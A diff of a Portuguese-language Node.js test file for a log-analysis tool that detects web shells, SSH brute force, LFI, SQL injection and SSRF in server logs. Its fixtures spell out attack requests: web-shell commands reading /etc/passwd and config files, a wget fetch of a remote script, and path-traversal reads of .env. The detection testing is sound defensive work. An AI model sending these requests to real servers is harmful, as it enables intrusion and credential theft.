@@ -5,7 +5,7 @@ import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 
 /**
- * Logs do quinto juri: robo mandando ?cmd=id para a home (mesma pagina, mesmo
+ * Prova de execucao do web shell e vizinhos: robo mandando ?cmd=id para a home (mesma pagina, mesmo
  * tamanho), leitores de um blog de tecnologia abrindo /tutorial.php?cmd=wget,
  * IPv4 mapeado em IPv6 no sshd, web shell com parametro de nome qualquer, um
  * escritorio inteiro atras do mesmo IP errando a senha, e exploracao com
@@ -17,7 +17,7 @@ const { buildRuleReport } = await import('../src/report/deterministic.js');
 const { EXAMPLES } = await import('../../frontend/src/components/landing/examples.js');
 
 async function run(name, lines) {
-  const dir = await mkdtemp(join(tmpdir(), 'sentinela-juri5-'));
+  const dir = await mkdtemp(join(tmpdir(), 'sentinela-teste-'));
   const p = join(dir, name);
   await writeFile(p, lines.join('\n'));
   const a = an.create({ name, origin: 'upload' });
@@ -47,7 +47,7 @@ const home = (size) => Array.from({ length: 40 }, (_, i) => W(`198.51.100.${21 +
 
 // ─────────────── 1. web shell so com prova de que o comando rodou ───────────────
 
-test('juri 5: robo manda ?cmd=id para a home e recebe a home (mesmo tamanho): tentativa, nunca invasor', async () => {
+test('robo manda ?cmd=id para a home e recebe a home (mesmo tamanho): tentativa, nunca invasor', async () => {
   const lines = [...home(() => 15360), W('203.0.113.200', '09:30:00', 'GET /index.php?cmd=id', 200, 15360, 'Mozilla/5.0 zgrab/0.x'), W('203.0.113.200', '09:30:01', 'GET /index.php?cmd=cat+/etc/passwd', 200, 15360, 'Mozilla/5.0 zgrab/0.x')];
   const { o, report } = await run('access.log', lines);
   const al = alert(o, 'web-shell');
@@ -77,7 +77,7 @@ test('juri 5: robo manda ?cmd=id para a home e recebe a home (mesmo tamanho): te
   assert.deepEqual(invaders(real), ['203.0.113.200']);
 });
 
-test('juri 5: seis leitores de um blog abrem /tutorial.php?cmd=wget (mesma pagina, mesmo tamanho): ninguem "obteve acesso"', async () => {
+test('seis leitores de um blog abrem /tutorial.php?cmd=wget (mesma pagina, mesmo tamanho): ninguem "obteve acesso"', async () => {
   const lines = [];
   for (let i = 0; i < 6; i++) {
     const ip = `198.51.100.${11 + i}`;
@@ -93,11 +93,15 @@ test('juri 5: seis leitores de um blog abrem /tutorial.php?cmd=wget (mesma pagin
   assert.doesNotMatch(report, /IPs obtiveram acesso/);
 });
 
-test('juri 5: web shell provado por envio, por respostas diferentes ou pela pagina sem o comando', async () => {
-  // script na pasta de uploads: alguem o enviou (um comando so ja basta)
-  const up = await analyze('access.log', [W('203.0.113.70', '11:00:00', 'GET /uploads/fotos/a.php?cmd=id', 200, 0, 'curl/8.5.0')]);
+test('web shell provado por envio, por respostas diferentes ou pela pagina sem o comando', async () => {
+  // script na pasta de uploads com o envio no log antes (de qualquer IP): um comando so ja basta
+  const up = await analyze('access.log', [W('198.51.100.70', '10:59:00', 'POST /perfil/foto', 200, 90), W('203.0.113.70', '11:00:00', 'GET /uploads/fotos/a.php?cmd=id', 200, 0, 'curl/8.5.0')]);
   assert.equal(alert(up, 'web-shell').severity, 'critica');
   assert.deepEqual(invaders(up), ['203.0.113.70']);
+  // a pasta sozinha, sem envio nenhum no log: o robo pede /uploads/shell.php em todo site
+  const bare = await analyze('access.log', [W('203.0.113.70', '11:00:00', 'GET /uploads/fotos/a.php?cmd=id', 200, 0, 'curl/8.5.0')]);
+  assert.equal(alert(bare, 'web-shell').severity, 'media');
+  assert.deepEqual(invaders(bare), []);
 
   // arquivo enviado por formulario e, depois, um script novo respondendo comando
   const form = await analyze('access.log', [W('203.0.113.71', '11:00:00', 'POST /perfil/avatar', 200, 90), W('203.0.113.71', '11:01:00', 'GET /img/a.php?cmd=id', 200, 54, 'curl/8.5.0')]);
@@ -120,7 +124,7 @@ test('juri 5: web shell provado por envio, por respostas diferentes ou pela pagi
   assert.match(report, /o script foi enviado ao site e executado a partir de IP externo, e o que ele rodou \(reconhecimento, leitura de senhas, download, sudo\)/);
 });
 
-test('juri 5: comando em parametro de nome qualquer num .php de plugin, tema ou upload', async () => {
+test('comando em parametro de nome qualquer num .php de plugin, tema ou upload', async () => {
   const P = '/wp-content/plugins/hello-dolly/hello.php';
   const cmds = [['uname+-a', 2534], ['id', 140], ['cat+/var/www/html/config.php', 2870], ['ls+-la+/home', 396], ['wget+-qO-+http://198.51.100.9/x.sh', 2091]];
   const lines = cmds.map(([c, b], i) => W('203.0.113.91', `12:0${i}:00`, `GET ${P}?z=${c}`, 200, b, 'Mozilla/5.0'));
@@ -153,7 +157,7 @@ test('juri 5: comando em parametro de nome qualquer num .php de plugin, tema ou 
 
 // ─────────────────────── 2. IPv4 mapeado em IPv6 no sshd ───────────────────────
 
-test('juri 5: sshd com "::ffff:203.0.113.44" e o mesmo IPv4 (forca bruta, acesso e IP no caso)', async () => {
+test('sshd com "::ffff:203.0.113.44" e o mesmo IPv4 (forca bruta, acesso e IP no caso)', async () => {
   const lines = [];
   for (let i = 0; i < 20; i++) lines.push(`Nov 28 06:00:${String(10 + i).padStart(2, '0')} web01 sshd[${110 + i}]: Failed password for deploy from ::ffff:203.0.113.44 port ${40010 + i} ssh2`);
   lines.push('Nov 28 06:00:30 web01 sshd[199]: Accepted password for deploy from ::ffff:203.0.113.44 port 49999 ssh2');
@@ -192,7 +196,7 @@ const OFFICE = [
   'Nov 28 09:04:59 web01 sshd[2012]: Accepted password for carla from 198.51.100.30 port 41316 ssh2',
 ];
 
-test('juri 5: tres pessoas no mesmo IP de escritorio erram a propria senha 3 vezes e entram: suspeita, nao invasao', async () => {
+test('tres pessoas no mesmo IP de escritorio erram a propria senha 3 vezes e entram: suspeita, nao invasao', async () => {
   const { o, report } = await run('auth.log', OFFICE);
   assert.equal(o.assessment.verdict, 'atividade_suspeita');
   assert.equal(o.cases.length, 0);
@@ -206,7 +210,7 @@ test('juri 5: tres pessoas no mesmo IP de escritorio erram a propria senha 3 vez
   assert.match(report, /provável escritório atrás do mesmo IP/);
 });
 
-test('juri 5: o mesmo IP vira invasao com conta que errou e nao entrou, muitas falhas por conta ou pos-invasao', async () => {
+test('o mesmo IP vira invasao com conta que errou e nao entrou, muitas falhas por conta ou pos-invasao', async () => {
   // uma quarta conta tentada que nunca entrou: lista de robo
   const extra = [...OFFICE.slice(0, 9), 'Nov 28 09:03:40 web01 sshd[2020]: Failed password for admin from 198.51.100.30 port 40001 ssh2', ...OFFICE.slice(9)];
   const a = await analyze('auth.log', extra);
@@ -228,7 +232,7 @@ test('juri 5: o mesmo IP vira invasao com conta que errou e nao entrou, muitas f
 
 // ─────────────── 5. exploracao respondida com resposta fora do normal ───────────────
 
-test('juri 5: LFI lendo arquivos diferentes, UNION com megabytes e SSRF ao metadado da nuvem com 200 sobem para critico', async () => {
+test('LFI lendo arquivos diferentes, UNION com megabytes e SSRF ao metadado da nuvem com 200 sobem para critico', async () => {
   const ua = 'python-requests/2.31';
   const lfi = await analyze('access.log', [W('203.0.113.90', '11:00:00', 'GET /download.php?arquivo=../../../../etc/passwd', 200, 2381, ua), W('203.0.113.90', '11:00:05', 'GET /download.php?arquivo=../../../../var/www/html/.env', 200, 1290, ua)]);
   const l = alert(lfi, 'web-exploracao-com-sucesso');
@@ -256,7 +260,7 @@ test('juri 5: LFI lendo arquivos diferentes, UNION com megabytes e SSRF ao metad
 
 // ──────────────────────────── 8. syslog RFC 5424 ────────────────────────────
 
-test('juri 5: syslog RFC 5424 ("<38>1 2026-...Z web01 sshd 7010 - - ...") segue o caminho do syslog classico', async () => {
+test('syslog RFC 5424 ("<38>1 2026-...Z web01 sshd 7010 - - ...") segue o caminho do syslog classico', async () => {
   const lines = [];
   for (let i = 0; i < 10; i++) lines.push(`<38>1 2026-11-28T15:00:${String(10 + i).padStart(2, '0')}.000Z web01 sshd ${7010 + i} - - Failed password for deploy from 203.0.113.42 port ${50010 + i} ssh2`);
   lines.push('<38>1 2026-11-28T15:00:40.000Z web01 sshd 7100 - - Accepted password for deploy from 203.0.113.42 port 59999 ssh2');
